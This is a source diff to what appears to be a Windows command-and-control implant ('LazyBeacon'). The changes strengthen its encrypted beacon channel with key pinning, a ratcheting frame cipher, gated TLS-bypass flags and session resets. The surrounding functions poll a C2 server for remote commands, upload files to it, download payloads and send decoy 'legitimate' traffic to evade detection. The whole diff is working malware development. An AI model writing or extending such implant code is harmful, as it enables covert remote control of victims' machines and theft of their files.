@@ -245,6 +245,7 @@ unsigned char OBF_USER_AGENT[] = { $OBF_UA_BYTES, 0 };
 #define MAX_RESPONSE_SIZE $MAX_SIZE
 #define MAX_DOWNLOAD_SIZE (64U * 1024U * 1024U)
 #define C2_URL "$URL"
+#define LB2_SERVER_PUBKEY_HEX "${LB2_SERVER_PUBKEY_HEX:-}"
 #define MALEABLE "$MALEABLE"
 #define CLIENT_ID "$CLIENT_ID"
 #define LCLIENT_ID L"$CLIENT_ID"
@@ -1693,6 +1694,7 @@ BOOL load_lazyconf() {
 
         // Configurar flags de seguridad para HTTPS
         if (request_flags & WINHTTP_FLAG_SECURE) {
+            #if defined(LZ_LAB_INSECURE_TLS) || defined(LZ2_INSECURE_TLS)
             DWORD flags = SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
                           SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
                           SECURITY_FLAG_IGNORE_UNKNOWN_CA |
@@ -1702,6 +1704,7 @@ BOOL load_lazyconf() {
                 printf("[-] Error configurando flags SSL (ignorando)\n");
                 fflush(stdout);
             }
+            #endif
         }
 
         // Basic auth over the embedded C2 credentials
@@ -3257,11 +3260,13 @@ BOOL UploadFileToC2(const char* url, const char* filePath) {
         if (!hRequest) break;
 
         if (secure) {
+            #if defined(LZ_LAB_INSECURE_TLS) || defined(LZ2_INSECURE_TLS)
             DWORD flags = SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
                           SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
                           SECURITY_FLAG_IGNORE_UNKNOWN_CA |
                           SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE;
             WinHttpSetOption(hRequest, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
+            #endif
         }
 
         // === Add multipart Content-Type ===
@@ -3736,10 +3741,12 @@ void simulateLegitimateTraffic(void* param) {
         }
 
         // Ignorar errores de certificado
+        #if defined(LZ_LAB_INSECURE_TLS) || defined(LZ2_INSECURE_TLS)
         DWORD flags = SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
                       SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
                       SECURITY_FLAG_IGNORE_UNKNOWN_CA;
         WinHttpSetOption(hRequest, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
+        #endif
 
         if (WinHttpSendRequest(hRequest, WINHTTP_NO_ADDITIONAL_HEADERS, 0, WINHTTP_NO_REQUEST_DATA, 0, 0, 0)) {
             WinHttpReceiveResponse(hRequest, NULL);
@@ -5095,6 +5102,7 @@ char* retry_http_request(const char* url, const char* method, const char* data, 
 
         // Configurar flags de seguridad para HTTPS
         if (request_flags & WINHTTP_FLAG_SECURE) {
+            #if defined(LZ_LAB_INSECURE_TLS) || defined(LZ2_INSECURE_TLS)
             DWORD flags = SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
                           SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
                           SECURITY_FLAG_IGNORE_UNKNOWN_CA |
@@ -5104,6 +5112,7 @@ char* retry_http_request(const char* url, const char* method, const char* data, 
                 printf("[-] Error configurando flags SSL\n");
                 fflush(stdout);
             }
+            #endif
         }
 
         // Add headers
@@ -5295,10 +5304,41 @@ typedef struct {
 
 static lb2_client_t g_lb2_client;
 static lb2_session_keys_t g_lb2_keys;
-static lb2_replay_t g_lb2_replay;
-static uint64_t g_lb2_counter = 1;
+static lb2_ratchet_t g_lb2_ratchet;
 static int g_lb2_ready = 0;
+static int g_lb2_frame_failures = 0;
 static char g_lb2_session_id[256] = "";
+
+static int lb2_hex_nibble(char c) {
+    if (c >= '0' && c <= '9') return c - '0';
+    if (c >= 'a' && c <= 'f') return c - 'a' + 10;
+    if (c >= 'A' && c <= 'F') return c - 'A' + 10;
+    return -1;
+}
+
+static int lb2_parse_pinned_pubkey(const char *hex, uint8_t out[32]) {
+    if (!hex) return -1;
+    size_t n = strlen(hex);
+    if (n != 64) return -1;
+    int nonzero = 0;
+    for (int i = 0; i < 32; ++i) {
+        int hi = lb2_hex_nibble(hex[i * 2]);
+        int lo = lb2_hex_nibble(hex[i * 2 + 1]);
+        if (hi < 0 || lo < 0) return -1;
+        out[i] = (uint8_t)((hi << 4) | lo);
+        if (out[i]) nonzero = 1;
+    }
+    return nonzero ? 0 : -1;
+}
+
+static void lb2_reset_session(void) {
+    g_lb2_ready = 0;
+    g_lb2_frame_failures = 0;
+    g_lb2_session_id[0] = '\0';
+    SecureZeroMemory(&g_lb2_keys, sizeof(g_lb2_keys));
+    SecureZeroMemory(&g_lb2_ratchet, sizeof(g_lb2_ratchet));
+    SecureZeroMemory(&g_lb2_client, sizeof(g_lb2_client));
+}
 
 static lb2_http_resp_t lb2_http_request(const char *url, const char *method,
                                         const unsigned char *body, size_t body_len,
@@ -5348,11 +5388,13 @@ static lb2_http_resp_t lb2_http_request(const char *url, const char *method,
     free(wmethod); free(wpath);
     if (!hRequest) { WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession); return out; }
     if (secure) {
+        #if defined(LZ_LAB_INSECURE_TLS) || defined(LZ2_INSECURE_TLS)
         DWORD flags = SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
                       SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
                       SECURITY_FLAG_IGNORE_UNKNOWN_CA |
                       SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE;
         WinHttpSetOption(hRequest, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
+        #endif
     }
     WCHAR headers[768] = L"";
     if (strcmp(method, "POST") == 0)
@@ -5384,7 +5426,7 @@ static lb2_http_resp_t lb2_http_request(const char *url, const char *method,
         got = 0;
         if (!WinHttpReadData(hRequest, chunk, sizeof(chunk), &got)) break;
         if (got == 0) break;
-        if (total + got > LB2_MAX_FRAME + LB2_HEADER_BYTES + LB2_TAG_BYTES) {
+        if (total + got > (size_t)LB2_MAX_FRAME + LB2_RATCHET_FRAME_HEADER_BYTES + 12 + LB2_TAG_BYTES) {
             free(resp); resp = NULL; total = 0; break;
         }
         unsigned char *next = (unsigned char *)realloc(resp, total + got + 1);
@@ -5405,36 +5447,39 @@ static lb2_http_resp_t lb2_http_request(const char *url, const char *method,
 
 static int lb2_ensure_session(void) {
     if (g_lb2_ready) return 0;
+    uint8_t pinned[32];
+    if (lb2_parse_pinned_pubkey(LB2_SERVER_PUBKEY_HEX, pinned) != 0) return -1;
     if (lb2_client_init(&g_lb2_client) != 0) return -1;
     const char *hello = NULL; size_t hello_len = 0;
     if (lb2_client_hello(&g_lb2_client, &hello, &hello_len) != 0 || !hello) return -1;
     char url[512];
     snprintf(url, sizeof(url), "%s/api/beacon/handshake", C2_URL);
     lb2_http_resp_t resp = lb2_http_request(url, "POST", (const unsigned char *)hello, hello_len, 0);
-    if (!resp.data || resp.len == 0) { free(resp.data); return -1; }
+    if (!resp.data || resp.len == 0) { free(resp.data); lb2_reset_session(); return -1; }
+    if (resp.status != 200) { free(resp.data); lb2_reset_session(); return -1; }
     const char *val = NULL; size_t vlen = 0;
-    if (lb2_json_field((const char *)resp.data, resp.len, "reply_b64", &val, &vlen) != 0 || vlen > 20000) {
-        free(resp.data); return -1;
+    if (lb2_json_field((const char *)resp.data, resp.len, "reply_b64", &val, &vlen) != 0 || vlen == 0 || vlen > 20000) {
+        free(resp.data); lb2_reset_session(); return -1;
     }
     char *reply_b64 = (char *)malloc(vlen + 1);
-    if (!reply_b64) { free(resp.data); return -1; }
+    if (!reply_b64) { free(resp.data); lb2_reset_session(); return -1; }
     memcpy(reply_b64, val, vlen); reply_b64[vlen] = '\0';
     val = NULL; vlen = 0;
     if (lb2_json_field((const char *)resp.data, resp.len, "session_id", &val, &vlen) != 0 ||
         vlen == 0 || vlen >= sizeof(g_lb2_session_id) || !lb2_session_id_valid(val, vlen)) {
-        free(reply_b64); free(resp.data); return -1;
+        free(reply_b64); free(resp.data); lb2_reset_session(); return -1;
     }
     memcpy(g_lb2_session_id, val, vlen); g_lb2_session_id[vlen] = '\0';
     free(resp.data);
     size_t reply_len = 0;
     char *reply = base64_decode(reply_b64, &reply_len);
     free(reply_b64);
-    if (!reply || reply_len == 0) { free(reply); return -1; }
-    int rc = lb2_client_finish(&g_lb2_client, reply, reply_len, &g_lb2_keys);
+    if (!reply || reply_len == 0) { free(reply); lb2_reset_session(); return -1; }
+    int rc = lb2_client_finish(&g_lb2_client, reply, reply_len, pinned, &g_lb2_keys);
     free(reply);
-    if (rc != 0) return -1;
-    lb2_replay_init(&g_lb2_replay);
-    g_lb2_counter = lb2_random_counter();
+    if (rc != 0) { lb2_reset_session(); return -1; }
+    if (lb2_ratchet_for_session(&g_lb2_ratchet, &g_lb2_keys, 0) != 0) { lb2_reset_session(); return -1; }
+    g_lb2_frame_failures = 0;
     g_lb2_ready = 1;
     return 0;
 }
@@ -5444,15 +5489,29 @@ static char *lb2_get_remote_command(void) {
     char url[512];
     snprintf(url, sizeof(url), "%s/api/lazybeacon/poll/%s", C2_URL, g_client_id);
     lb2_http_resp_t resp = lb2_http_request(url, "GET", NULL, 0, 1);
-    if (!resp.data || resp.len < LB2_HEADER_BYTES + LB2_TAG_BYTES) { free(resp.data); return NULL; }
+    if (resp.status == 401 || resp.status == 403) {
+        free(resp.data);
+        lb2_reset_session();
+        return NULL;
+    }
+    if (!resp.data || resp.len < LB2_RATCHET_FRAME_HEADER_BYTES + 12 + 16 || resp.status != 200) {
+        free(resp.data);
+        return NULL;
+    }
     size_t cap = resp.len + 1;
     char *plain = (char *)malloc(cap);
     if (!plain) { free(resp.data); return NULL; }
     size_t plen = 0;
-    int rc = lb2_open(&g_lb2_keys, 1, resp.data, resp.len, NULL, 0, &g_lb2_replay,
-                      (unsigned char *)plain, cap, &plen);
+    int rc = lb2_ratchet_open_frame(&g_lb2_ratchet, 1, resp.data, resp.len, NULL, 0,
+                                    (unsigned char *)plain, cap, &plen);
     free(resp.data);
-    if (rc != 0) { free(plain); g_lb2_ready = 0; return NULL; }
+    if (rc != 0) {
+        free(plain);
+        g_lb2_frame_failures++;
+        if (g_lb2_frame_failures >= 5) lb2_reset_session();
+        return NULL;
+    }
+    g_lb2_frame_failures = 0;
     plain[plen] = '\0';
     if (plen == 0) { free(plain); return NULL; }
     return plain;
@@ -5461,16 +5520,18 @@ static char *lb2_get_remote_command(void) {
 static int lb2_send_report(const char *json_str) {
     if (!json_str || lb2_ensure_session() != 0) return -1;
     size_t jl = strlen(json_str);
-    size_t cap = jl + 128;
+    size_t cap = jl + 256;
     unsigned char *sealed = (unsigned char *)malloc(cap);
     size_t slen = 0;
-    if (!sealed || lb2_seal(&g_lb2_keys, 0, g_lb2_counter++, (const unsigned char *)json_str,
-                            jl, NULL, 0, sealed, cap, &slen) != 0) {
+    if (!sealed || lb2_ratchet_seal_frame(&g_lb2_ratchet, 0,
+                                          (const unsigned char *)json_str, jl,
+                                          NULL, 0, sealed, cap, &slen, NULL, NULL) != 0) {
         free(sealed); return -1;
     }
     char url[512];
     snprintf(url, sizeof(url), "%s/api/lazybeacon/report/%s", C2_URL, g_client_id);
     lb2_http_resp_t resp = lb2_http_request(url, "POST", sealed, slen, 1);
+    if (resp.status == 401 || resp.status == 403) lb2_reset_session();
     int ok = (resp.status == 200) ? 0 : -1;
     free(resp.data);
     free(sealed);
@@ -5537,10 +5598,12 @@ unsigned char* DownloadToBuffer(const char* url, DWORD* fileSize) {
                                             open_flags);
     if (!hRequest) goto cleanup_connect;
 
+    #if defined(LZ_LAB_INSECURE_TLS) || defined(LZ2_INSECURE_TLS)
     DWORD flags = SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
                   SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
                   SECURITY_FLAG_IGNORE_UNKNOWN_CA;
     WinHttpSetOption(hRequest, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
+    #endif
 
     if (!WinHttpSendRequest(hRequest, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
                             WINHTTP_NO_REQUEST_DATA, 0, 0, 0))
